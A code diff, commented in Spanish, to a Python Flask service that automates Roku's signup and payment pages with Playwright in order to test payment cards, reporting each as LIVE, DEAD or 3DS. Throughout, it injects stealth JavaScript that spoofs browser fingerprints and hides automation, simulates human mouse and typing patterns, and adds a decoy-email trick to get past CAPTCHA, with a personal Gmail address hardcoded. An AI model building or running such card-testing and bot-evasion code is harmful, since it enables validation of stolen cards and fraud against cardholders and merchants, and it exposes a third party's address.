@@ -20,6 +20,10 @@ CAPTCHA_WAIT = int(os.environ.get('CAPTCHA_WAIT', '180'))
 MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '3'))
 MAX_SIGNUP_RETRIES = int(os.environ.get('MAX_SIGNUP_RETRIES', '5'))
 
+# 🔥 TRUCO ANTI-CAPTCHA: email señuelo (ya registrado en Roku)
+DECOY_EMAIL = os.environ.get('DECOY_EMAIL', 'federicoperez2826@gmail.com')
+DECOY_ERROR_TIMEOUT = int(os.environ.get('DECOY_ERROR_TIMEOUT', '15'))
+
 FIXED_NAME = "aa"
 FIXED_LASTNAME = "aa"
 FIXED_PASSWORD = "aaaaaaaa"
@@ -97,10 +101,9 @@ class TempEmailGuerrilla:
 
 
 # =====================================================================
-# CHECKER ROKU — ANTI-DETECCIÓN + HUMANO
+# CHECKER ROKU — ANTI-DETECCIÓN + TRUCO DECOY
 # =====================================================================
 class RokuSignupChecker:
-    # 🔥 Velocidad HUMANA: pausas largas y variables
     PAUSE = 2.5
     PAYMENT_PAUSE = 3.0
     SELECT_TIMEOUT = 2000
@@ -109,18 +112,13 @@ class RokuSignupChecker:
         self.headless = headless
         self.url = ROKU_SIGNUP_URL
 
-    # ---------- Stealth JS extendido ----------
+    # ---------- Stealth JS extendido (sin cambios) ----------
     def _stealth_js(self):
         return """
-            // Override webdriver
             Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
-            
-            // Real language
             Object.defineProperty(navigator, 'languages', {
                 get: () => ['es-MX', 'es', 'en-US', 'en']
             });
-            
-            // Plugins reales (Firefox)
             Object.defineProperty(navigator, 'plugins', {
                 get: () => [
                     { name: 'PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format' },
@@ -128,8 +126,6 @@ class RokuSignupChecker:
                     { name: 'Chromium PDF Viewer', filename: 'internal-pdf-viewer', description: 'Portable Document Format' }
                 ]
             });
-            
-            // Chrome object (para pasar checks que esperan Chrome)
             if (!window.chrome) {
                 window.chrome = {
                     runtime: {},
@@ -138,8 +134,6 @@ class RokuSignupChecker:
                     app: {}
                 };
             }
-            
-            // Permissions query override
             if (navigator.permissions && navigator.permissions.query) {
                 const originalQuery = navigator.permissions.query.bind(navigator.permissions);
                 navigator.permissions.query = (parameters) => (
@@ -148,21 +142,17 @@ class RokuSignupChecker:
                         originalQuery(parameters)
                 );
             }
-            
-            // Hardware concurrency realista
             Object.defineProperty(navigator, 'hardwareConcurrency', { get: () => 8 });
             Object.defineProperty(navigator, 'deviceMemory', { get: () => 8 });
             Object.defineProperty(navigator, 'platform', { get: () => 'Win32' });
-            
-            // WebGL vendor (importante para anti-bot)
+
             const getParameter = WebGLRenderingContext.prototype.getParameter;
             WebGLRenderingContext.prototype.getParameter = function(parameter) {
                 if (parameter === 37445) return 'Intel Inc.';
                 if (parameter === 37446) return 'Intel Iris OpenGL Engine';
                 return getParameter.call(this, parameter);
             };
-            
-            // Canvas fingerprint (añadir ruido aleatorio)
+
             const originalToDataURL = HTMLCanvasElement.prototype.toDataURL;
             HTMLCanvasElement.prototype.toDataURL = function() {
                 const ctx = this.getContext('2d');
@@ -175,14 +165,12 @@ class RokuSignupChecker:
                 }
                 return originalToDataURL.apply(this, arguments);
             };
-            
-            // Remove CDP detections
+
             delete window.cdc_adoQpoasnfa76pfcZLmcfl_Array;
             delete window.cdc_adoQpoasnfa76pfcZLmcfl_Promise;
             delete window.cdc_adoQpoasnfa76pfcZLmcfl_Symbol;
         """
 
-    # ---------- User Agent Firefox real (rotativo) ----------
     def _random_user_agent(self):
         return random.choice([
             "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0",
@@ -193,7 +181,6 @@ class RokuSignupChecker:
         ])
 
     def _random_viewport(self):
-        """Viewport ligeramente aleatorio como un usuario real."""
         return random.choice([
             {'width': 1366, 'height': 768},
             {'width': 1920, 'height': 1080},
@@ -222,11 +209,9 @@ class RokuSignupChecker:
 
     # ---------- Movimiento de mouse con curva Bezier ----------
     def _bezier_move(self, page, start, end, steps=25):
-        """Mueve el ratón con curva Bezier (más humano que línea recta)."""
         try:
             sx, sy = start
             ex, ey = end
-            # Punto de control aleatorio para la curva
             cx = sx + (ex - sx) * 0.5 + random.randint(-100, 100)
             cy = sy + (ey - sy) * 0.5 + random.randint(-100, 100)
             for i in range(1, steps + 1):
@@ -239,9 +224,7 @@ class RokuSignupChecker:
             logger.debug(f"bezier_move: {e}")
 
     def _human_move_to(self, page, x, y):
-        """Mueve el mouse a coordenadas con curva."""
         try:
-            # Posición actual aproximada
             vp = page.viewport_size or {'width': 1366, 'height': 768}
             current = (random.randint(100, vp['width']-100), random.randint(100, vp['height']-100))
             self._bezier_move(page, current, (x, y))
@@ -249,22 +232,16 @@ class RokuSignupChecker:
             try: page.mouse.move(x, y)
             except: pass
 
-    # ---------- Warm-up: simular que el usuario "mira" la página ----------
     def _warmup(self, page, seconds=8):
-        """Simula actividad humana antes de interactuar."""
         logger.info(f"🔥 Warm-up: simulando actividad humana por {seconds}s...")
         start = time.time()
         vp = page.viewport_size or {'width': 1366, 'height': 768}
-
         while time.time() - start < seconds:
             try:
-                # Movimiento de ratón aleatorio
                 tx = random.randint(150, vp['width'] - 150)
                 ty = random.randint(150, vp['height'] - 150)
                 self._human_move_to(page, tx, ty)
                 self._human_delay(0.4, 1.0)
-
-                # Scroll ocasional
                 if random.random() < 0.4:
                     scroll_amount = random.randint(80, 400)
                     page.mouse.wheel(0, scroll_amount)
@@ -272,18 +249,13 @@ class RokuSignupChecker:
                     if random.random() < 0.6:
                         page.mouse.wheel(0, -random.randint(50, 150))
                     self._human_delay(0.3, 0.8)
-
-                # Pausa de "lectura"
                 self._human_delay(0.5, 1.5)
             except Exception as e:
                 logger.debug(f"warmup: {e}")
                 break
-
         logger.info("🔥 Warm-up completado")
 
-    # ---------- Mouse jiggle (movimiento entre acciones) ----------
     def _jiggle(self, page):
-        """Movimiento de ratón aleatorio entre acciones."""
         try:
             vp = page.viewport_size or {'width': 1366, 'height': 768}
             tx = random.randint(100, vp['width'] - 100)
@@ -292,38 +264,26 @@ class RokuSignupChecker:
             self._human_delay(0.3, 0.8)
         except: pass
 
-    # ---------- Typing con delays variables ----------
     def _human_type(self, page, locator, value, field_name):
-        """Escribe caracter por caracter con delays variables."""
         try:
             locator.scroll_into_view_if_needed(timeout=3000)
-
-            # Mover mouse al campo antes de clickear
             box = locator.bounding_box()
             if box:
                 tx = box['x'] + box['width'] * random.uniform(0.4, 0.6)
                 ty = box['y'] + box['height'] * random.uniform(0.4, 0.6)
                 self._human_move_to(page, tx, ty)
                 self._human_delay(0.2, 0.5)
-
             locator.click()
             self._human_delay(0.3, 0.7)
-
-            # Limpiar
             locator.fill("")
             self._human_delay(0.2, 0.4)
-
-            # Escribir con ritmo variable (más humano que delay fijo)
-            for i, char in enumerate(value):
+            for char in value:
                 locator.type(char, delay=0)
-                # Delay variable: a veces rápido, a veces lento
                 if random.random() < 0.15:
-                    time.sleep(random.uniform(0.15, 0.4))  # pausa humana
+                    time.sleep(random.uniform(0.15, 0.4))
                 else:
                     time.sleep(random.uniform(0.05, 0.15))
-
             self._human_delay(0.3, 0.6)
-
             if locator.input_value() == value:
                 logger.info(f"   ✅ {field_name} = '{value}'")
                 return True
@@ -332,18 +292,14 @@ class RokuSignupChecker:
             logger.debug(f"human_type {field_name}: {e}")
             return False
 
-    # ---------- Fill genérico humano ----------
     def _try_fill(self, page, candidates, value, field_name):
         for sel in candidates:
             try:
                 loc = page.locator(sel).first
                 if loc.count() == 0: continue
                 if not loc.is_visible() or not loc.is_editable(): continue
-
-                # Highlight
                 try: loc.evaluate("el => el.style.outline = '3px solid red'")
                 except: pass
-
                 if self._human_type(page, loc, value, field_name):
                     return True
             except Exception as e:
@@ -351,40 +307,30 @@ class RokuSignupChecker:
         logger.error(f"   ❌ NO se pudo rellenar {field_name}")
         return False
 
-    # ---------- Fill MUI (para tarjeta) ----------
     def _fill_mui_input(self, page, selector_candidates, value, field_name):
         value_digits = re.sub(r'\D', '', value)
         is_numeric = len(value_digits) >= 6
-
         for sel in selector_candidates:
             try:
                 loc = page.locator(sel).first
                 if loc.count() == 0: continue
                 if not loc.is_visible(): continue
-
                 try: loc.evaluate("el => el.style.outline = '3px solid lime'")
                 except: pass
-
-                # Mover mouse al campo
                 box = loc.bounding_box()
                 if box:
                     tx = box['x'] + box['width'] * random.uniform(0.4, 0.6)
                     ty = box['y'] + box['height'] * random.uniform(0.4, 0.6)
                     self._human_move_to(page, tx, ty)
                     self._human_delay(0.2, 0.5)
-
                 loc.click()
                 self._human_delay(0.2, 0.4)
                 loc.fill("", timeout=3000)
                 self._human_delay(0.1, 0.3)
-
-                # Typing humano
                 for char in value:
                     loc.type(char, delay=0)
                     time.sleep(random.uniform(0.04, 0.12))
-
                 self._human_delay(0.4, 0.8)
-
                 current = loc.input_value()
                 current_digits = re.sub(r'\D', '', current)
                 match = (current_digits == value_digits) if is_numeric else (current == value)
@@ -396,19 +342,16 @@ class RokuSignupChecker:
         logger.error(f"      ❌ NO se pudo rellenar {field_name}")
         return False
 
-    # ---------- Card number smart ----------
     def _replace_card_number(self, page, card_number):
         expected_digits = re.sub(r'\D', '', card_number)
         for sel in ['input#roku-pay-card-form-number', 'input[data-cy="roku-pay-card-form-number-input"]', 'input[name="cc_number"]']:
             try:
                 loc = page.locator(sel).first
                 if loc.count() == 0 or not loc.is_visible(): continue
-
                 box = loc.bounding_box()
                 if box:
                     self._human_move_to(page, box['x'] + box['width']/2, box['y'] + box['height']/2)
                     self._human_delay(0.2, 0.4)
-
                 loc.dblclick()
                 self._human_delay(0.3, 0.6)
                 page.keyboard.press("Backspace")
@@ -416,13 +359,10 @@ class RokuSignupChecker:
                 if loc.input_value():
                     loc.fill("")
                     self._human_delay(0.1, 0.3)
-
                 for char in card_number:
                     loc.type(char, delay=0)
                     time.sleep(random.uniform(0.05, 0.15))
-
                 self._human_delay(0.4, 0.8)
-
                 if re.sub(r'\D', '', loc.input_value()) == expected_digits:
                     logger.info(f"      ✅ Número reemplazado = '{loc.input_value()}'")
                     return True
@@ -466,7 +406,7 @@ class RokuSignupChecker:
         try:
             btn = page.locator('button:has(svg path[d*="M4.565 4.146"])').first
             if btn.count() > 0 and btn.is_visible():
-                self._human_move_to(page, 0, 0)  # mover mouse primero
+                self._human_move_to(page, 0, 0)
                 btn.click()
                 self._human_delay(1.5, 2.5)
                 return True
@@ -544,14 +484,11 @@ class RokuSignupChecker:
         start = time.time()
         while time.time() - start < timeout:
             try:
-                # 3DS: popup
                 try:
                     if len(page.context.pages) > 1:
                         logger.info(f"   🛡️ Popup → 3DS")
                         return '3DS'
                 except: pass
-
-                # 3DS: iframe
                 try:
                     for frame in page.frames:
                         fu = frame.url.lower()
@@ -563,7 +500,6 @@ class RokuSignupChecker:
                 content_lower = page.content().lower()
                 content_raw = page.content()
 
-                # 3DS: texto
                 if any(k in content_lower for k in [
                     '3d secure', 'authentication required', 'verify your identity',
                     'verificación de seguridad', 'challenge required', 'autenticación de tarjeta'
@@ -574,11 +510,9 @@ class RokuSignupChecker:
                 if 'se produjo un error' in content_lower:
                     logger.warning(f"   ⚠️ 'Se produjo un error' → reintentando")
                     return 'ERROR_TEMP'
-
                 if 'no se puede validar' in content_lower or 'comprueba los datos' in content_lower:
                     logger.info(f"   ❌ DEAD")
                     return 'DEAD'
-
                 if ('se guardó tu método de pago' in content_lower or
                         'se guardo tu metodo de pago' in content_lower):
                     logger.info(f"   ✅ Modal verde → LIVE")
@@ -586,7 +520,6 @@ class RokuSignupChecker:
                     if 'se produjo un error' in page.content().lower(): return 'ERROR_TEMP'
                     if 'no se puede validar' in page.content().lower(): return 'DEAD'
                     return 'LIVE'
-
                 card_pattern = rf'[•●○▪▫◾◽*]{{2,}}\s*{re.escape(card_last4)}\b'
                 if re.search(card_pattern, content_raw):
                     logger.info(f"   ✅ Tarjeta ****{card_last4} listada → LIVE")
@@ -594,7 +527,6 @@ class RokuSignupChecker:
                     if 'se produjo un error' in page.content().lower(): return 'ERROR_TEMP'
                     if 'no se puede validar' in page.content().lower(): return 'DEAD'
                     return 'LIVE'
-
             except Exception as e:
                 logger.debug(f"      ✗ detect: {e}")
             time.sleep(1)
@@ -602,7 +534,6 @@ class RokuSignupChecker:
         return 'UNKNOWN'
 
     def _click_save_button(self, page):
-        # Mover mouse primero (humano)
         self._jiggle(page)
         self._human_delay(0.3, 0.8)
         for btn_sel in ['button[data-cy*="submit" i]', 'button[data-cy*="save" i]', 'button[type="submit"]']:
@@ -676,16 +607,44 @@ class RokuSignupChecker:
             except: pass
         return False
 
-    # ---------- REGISTRO con warm-up ----------
-    def _fill_registration(self, page, email):
-        page.wait_for_selector('input', timeout=30000)
-        self._human_delay(2.0, 4.0)
+    # ==================================================================
+    # 🔥 TRUCO ANTI-CAPTCHA — DETECCIÓN DEL ERROR DE EMAIL EN USO
+    # ==================================================================
+    def _detect_email_in_use_error(self, page, timeout=DECOY_ERROR_TIMEOUT):
+        error_keywords = [
+            'ya está en uso', 'ya esta en uso',
+            'ya está registrado', 'ya esta registrado',
+            'ya está asociado', 'ya esta asociado',
+            'ya existe una cuenta', 'ya tiene una cuenta', 'ya tienes una cuenta',
+            'correo ya registrado', 'correo ya en uso',
+            'correo electrónico ya', 'el correo ya',
+            'este correo ya', 'esta dirección de correo ya',
+            'no está disponible', 'no esta disponible',
+            'already in use', 'already registered', 'already exists',
+            'email already', 'email address is already', 'is already associated',
+        ]
+        start = time.time()
+        while time.time() - start < timeout:
+            try:
+                content = page.content().lower()
+                for kw in error_keywords:
+                    if kw in content:
+                        logger.info(f"   ✅ Error detectado en página: '{kw}'")
+                        return True
+            except Exception as e:
+                logger.debug(f"   ✗ detect_email_error: {e}")
+            time.sleep(1)
+        return False
 
-        # 🔥 WARM-UP antes de interactuar (simula "leer" la página)
-        self._warmup(page, seconds=6)
-
-        logger.info("▶️ EMAIL...")
-        self._try_fill(page, ['input[type="email"]', 'input#email'], email, "EMAIL")
+    # ==================================================================
+    # RELLENO DE FORMULARIO (dividido para reusar con decoy y real)
+    # ==================================================================
+    def _fill_form_fields(self, page, email, label="EMAIL"):
+        """Rellena todos los campos del formulario con el email indicado.
+        NO hace warmup, NO hace submit. Retorna True si el email se rellenó."""
+        ok_email = self._try_fill(page, ['input[type="email"]', 'input#email'], email, label)
+        if not ok_email:
+            return False
         self._human_delay(1.0, 2.0)
         self._jiggle(page)
 
@@ -703,29 +662,119 @@ class RokuSignupChecker:
         self._jiggle(page)
 
         logger.info("▶️ FECHA...")
-        self._select_option_safe(page.locator('select#birthMonth').first, [FIXED_BIRTH_MONTH_VALUE, '01'], ['Enero'], 'birthMonth')
+        self._select_option_safe(page.locator('select#birthMonth').first,
+                                 [FIXED_BIRTH_MONTH_VALUE, '01'], ['Enero'], 'birthMonth')
         self._human_delay(0.4, 0.8)
-        self._select_option_safe(page.locator('select#birthDay').first, [FIXED_BIRTH_DAY_VALUE, '15'], ['15'], 'birthDay')
+        self._select_option_safe(page.locator('select#birthDay').first,
+                                 [FIXED_BIRTH_DAY_VALUE, '15'], ['15'], 'birthDay')
         self._human_delay(0.4, 0.8)
-        self._select_option_safe(page.locator('select#birthYear').first, [FIXED_BIRTH_YEAR_VALUE, '1990'], ['1990'], 'birthYear')
+        self._select_option_safe(page.locator('select#birthYear').first,
+                                 [FIXED_BIRTH_YEAR_VALUE, '1990'], ['1990'], 'birthYear')
         self._human_delay(0.8, 1.5)
 
         logger.info("▶️ SEXO...")
-        self._select_option_safe(page.locator('select#gender').first, FIXED_GENDER_VALUES, ['Masculino', 'Male', 'M'], 'gender')
+        self._select_option_safe(page.locator('select#gender').first,
+                                 FIXED_GENDER_VALUES, ['Masculino', 'Male', 'M'], 'gender')
         self._human_delay(0.8, 1.5)
         self._jiggle(page)
 
         logger.info("▶️ CHECKBOXES...")
-        for cb_id in ['ageAgreement', 'termsAndConditionsAgreement', 'latamPrivacyAgreement', 'newsLetterAgreement']:
+        for cb_id in ['ageAgreement', 'termsAndConditionsAgreement',
+                      'latamPrivacyAgreement', 'newsLetterAgreement']:
             loc = page.locator(f'input#{cb_id}').first
             if loc.count() > 0:
-                try:
-                    loc.check(force=True, timeout=3000)
+                try: loc.check(force=True, timeout=3000)
                 except: pass
                 self._human_delay(0.4, 0.9)
         self._human_delay(1.5, 2.5)
+        return True
 
-    # ---------- FLUJO check-card (frontend) ----------
+    def _fill_registration(self, page, email):
+        """Versión legacy con warm-up inicial. Se usa en el fallback."""
+        page.wait_for_selector('input', timeout=30000)
+        self._human_delay(2.0, 4.0)
+        self._warmup(page, seconds=6)
+        return self._fill_form_fields(page, email, "EMAIL")
+
+    def _click_continue(self, page, label="Continuar"):
+        try:
+            btn = page.get_by_role("button", name=re.compile(rf"{label}", re.IGNORECASE))
+            if btn.count() == 0:
+                logger.warning(f"   ⚠️ No se encontró botón '{label}'")
+                return False
+            btn.first.scroll_into_view_if_needed(timeout=3000)
+            box = btn.first.bounding_box()
+            if box:
+                self._human_move_to(page, box['x'] + box['width']/2, box['y'] + box['height']/2)
+                self._human_delay(0.3, 0.7)
+            btn.first.click()
+            logger.info(f"   ✅ Clic en '{label}'")
+            return True
+        except Exception as e:
+            logger.error(f"   ❌ No se pudo clicar '{label}': {e}")
+            return False
+
+    # ==================================================================
+    # 🔥 FLUJO CON EMAIL SEÑUELO (2 FASES) + FALLBACK
+    # ==================================================================
+    def _register_with_decoy(self, page, real_email):
+        """
+        Intenta registrar usando el truco del email señuelo.
+        1) Rellenar con DECOY_EMAIL → submit → error "ya en uso" (sin captcha)
+        2) Cambiar solo el email al real → submit → registro exitoso (sin captcha)
+        Si algo falla en el truco, hace fallback al flujo clásico.
+        Retorna True si el click de Continuar se ejecutó (con o sin decoy).
+        """
+        page.wait_for_selector('input', timeout=30000)
+        self._human_delay(2.0, 4.0)
+        self._warmup(page, seconds=6)
+
+        # ============ FASE 1: DECOY ============
+        logger.info("🎭 FASE 1: Submit con email señuelo (calienta sesión, evita captcha)")
+        logger.info(f"   📧 Decoy: {DECOY_EMAIL}")
+
+        decoy_ok = self._fill_form_fields(page, DECOY_EMAIL, "EMAIL (decoy)")
+        if decoy_ok and self._click_continue(page, "Continuar"):
+            logger.info(f"   ⏳ Esperando error 'email en uso' (máx {DECOY_ERROR_TIMEOUT}s)...")
+            if self._detect_email_in_use_error(page, timeout=DECOY_ERROR_TIMEOUT):
+                logger.info("   ✅ Error 'email en uso' detectado → decoy funcionó")
+                self._human_delay(1.5, 2.5)
+
+                # ============ FASE 2: EMAIL REAL ============
+                logger.info(f"🎭 FASE 2: Reemplazar con email real: {real_email}")
+                try:
+                    current_val = page.locator('input[type="email"]').first.input_value()
+                    logger.info(f"   📧 Valor actual del field: '{current_val}'")
+                except: pass
+
+                if self._try_fill(page, ['input[type="email"]', 'input#email'],
+                                  real_email, "EMAIL (real)"):
+                    self._human_delay(1.5, 2.5)
+                    if self._click_continue(page, "Continuar"):
+                        logger.info("   ✅ Segundo submit realizado con email real")
+                        return True
+                logger.warning("   ⚠️ FASE 2 falló → cayendo a fallback")
+            else:
+                logger.warning("   ⚠️ No apareció error del decoy → cayendo a fallback")
+        else:
+            logger.warning("   ⚠️ No se pudo rellenar/enviar el decoy → cayendo a fallback")
+
+        # ============ FALLBACK: flujo clásico ============
+        logger.info("🔁 FALLBACK: flujo clásico sin decoy")
+        try:
+            page.goto(self.url, wait_until='domcontentloaded', timeout=60000)
+            self._human_delay(2.0, 4.0)
+            if not self._fill_registration(page, real_email):
+                logger.error("   ❌ Fallback: no se pudo rellenar")
+                return False
+            return self._click_continue(page, "Continuar")
+        except Exception as e:
+            logger.error(f"   ❌ Fallback excepción: {e}")
+            return False
+
+    # ==================================================================
+    # FLUJO check-card (frontend)
+    # ==================================================================
     def check_single_card(self, card_string, amount_str):
         parts = card_string.strip().split('|')
         if len(parts) < 4:
@@ -748,7 +797,6 @@ class RokuSignupChecker:
             playwright = browser = context = page = None
             try:
                 playwright = sync_playwright().start()
-                # 🔥 FIREFOX en lugar de Chromium (mucho menos detectado)
                 browser = playwright.firefox.launch(
                     headless=self.headless,
                     firefox_user_prefs={
@@ -784,27 +832,20 @@ class RokuSignupChecker:
                 context.add_init_script(self._stealth_js())
                 page = context.new_page()
 
-                # Navigate
                 logger.info(f"🌐 Navegando a {self.url}")
                 page.goto(self.url, wait_until='domcontentloaded', timeout=60000)
                 self._human_delay(2.0, 4.0)
-
-                # 🔥 WARM-UP inicial largo (simula que el usuario "lee" la página)
                 self._warmup(page, seconds=8)
 
-                # Fill form
-                self._fill_registration(page, email)
-
-                # Clic Continuar
                 url_before = page.url
-                btn = page.get_by_role("button", name=re.compile(r"Continuar", re.IGNORECASE))
-                if btn.count() > 0:
-                    box = btn.first.bounding_box()
-                    if box:
-                        self._human_move_to(page, box['x'] + box['width']/2, box['y'] + box['height']/2)
-                        self._human_delay(0.3, 0.7)
-                    btn.first.click()
-                    logger.info("   ✅ Clic en Continuar")
+
+                # 🔥 TRUCO: registrar con decoy→real (o fallback)
+                registered = self._register_with_decoy(page, email)
+                if not registered:
+                    logger.warning(f"[check-card] Intento {signup_attempt}: registro no completado → reintentando")
+                    self._cleanup(page, context, browser, playwright)
+                    self._human_delay(5, 10)
+                    continue
 
                 # Esperar cambio de URL
                 url_changed = False
@@ -823,7 +864,6 @@ class RokuSignupChecker:
 
                 self._human_settle(page, seconds=10)
 
-                # Payment
                 try:
                     page.goto(ROKU_PAYMENT_URL, wait_until="networkidle", timeout=60000)
                 except PlaywrightTimeout: pass
@@ -869,7 +909,6 @@ class RokuSignupChecker:
                     final_status = result
                     break
 
-                # Screenshot
                 screenshot_b64 = None
                 try:
                     ss = page.screenshot(full_page=True)
@@ -914,7 +953,6 @@ class RokuSignupChecker:
             'response': {}
         }
 
-    # ---------- settle humano (usado por payment) ----------
     def _human_settle(self, page, seconds=10):
         logger.info(f"⏸️ Settle humano {seconds}s...")
         start = time.time()
@@ -930,7 +968,7 @@ class RokuSignupChecker:
                     self._human_delay(0.3, 0.7)
             except: break
 
-    # ---------- create_account (para /api/create-single) ----------
+    # ---------- create_account (para /api/create-single y batch) ----------
     def _process_payment(self, page, cards=None):
         if cards is None: cards = CARD_INPUTS
         PP = self.PAYMENT_PAUSE
@@ -1048,11 +1086,15 @@ class RokuSignupChecker:
                 self._human_delay(2.0, 4.0)
                 self._warmup(page, seconds=8)
 
-                self._fill_registration(page, email)
-
                 url_before = page.url
-                btn = page.get_by_role("button", name=re.compile(r"Continuar", re.IGNORECASE))
-                if btn.count() > 0: btn.first.click()
+
+                # 🔥 TRUCO: registrar con decoy→real (o fallback)
+                registered = self._register_with_decoy(page, email)
+                if not registered:
+                    logger.warning(f"⚠️ Intento {signup_attempt}: registro no completado → reintentando")
+                    self._cleanup(page, context, browser, playwright)
+                    self._human_delay(5, 10)
+                    continue
 
                 url_changed = False
                 try:
@@ -1110,7 +1152,8 @@ def process_batch_worker(quantity, stop_on_success):
         if result.get('status') == 'SUCCESS':
             checking_status['success'] += 1
             if stop_on_success: checking_status['active'] = False; break
-        else: checking_status['error'] += 1
+        else:
+            checking_status['error'] += 1
         time.sleep(random.uniform(10, 20))
     checking_status['active'] = False
 
@@ -1118,8 +1161,9 @@ def process_batch_worker(quantity, stop_on_success):
 @app.route('/')
 def index():
     return jsonify({
-        "status": "online", "service": "Roku Creator + Payment (anti-detección)",
-        "version": "3.0", "engine": "firefox",
+        "status": "online", "service": "Roku Creator + Payment (anti-detección + decoy)",
+        "version": "3.1", "engine": "firefox",
+        "decoy_email": DECOY_EMAIL,
         "endpoints": {
             "check_card": "/api/check-card (POST)",
             "create_single": "/api/create-single (POST)",
@@ -1131,7 +1175,8 @@ def index():
 
 @app.route('/api/health', methods=['GET'])
 def health_check():
-    return jsonify({'status': 'online', 'version': '3.0', 'engine': 'firefox',
+    return jsonify({'status': 'online', 'version': '3.1', 'engine': 'firefox',
+                    'decoy_email': DECOY_EMAIL,
                     'timestamp': datetime.now().isoformat()})
 
 
@@ -1224,6 +1269,7 @@ def cancel_batch():
 if __name__ == '__main__':
     port = int(os.environ.get('PORT', 8080))
     debug = os.environ.get('FLASK_ENV', 'production') == 'development'
-    logger.info(f"🚀 Servidor v3.0 puerto {port} | Headless: {HEADLESS} | Motor: FIREFOX")
+    logger.info(f"🚀 Servidor v3.1 puerto {port} | Headless: {HEADLESS} | Motor: FIREFOX")
     logger.info(f"🛡️ Anti-detección: stealth JS + Bezier mouse + warm-up")
+    logger.info(f"🎭 Truco decoy: {DECOY_EMAIL} (espera error máx {DECOY_ERROR_TIMEOUT}s)")
     app.run(host='0.0.0.0', port=port, debug=debug)
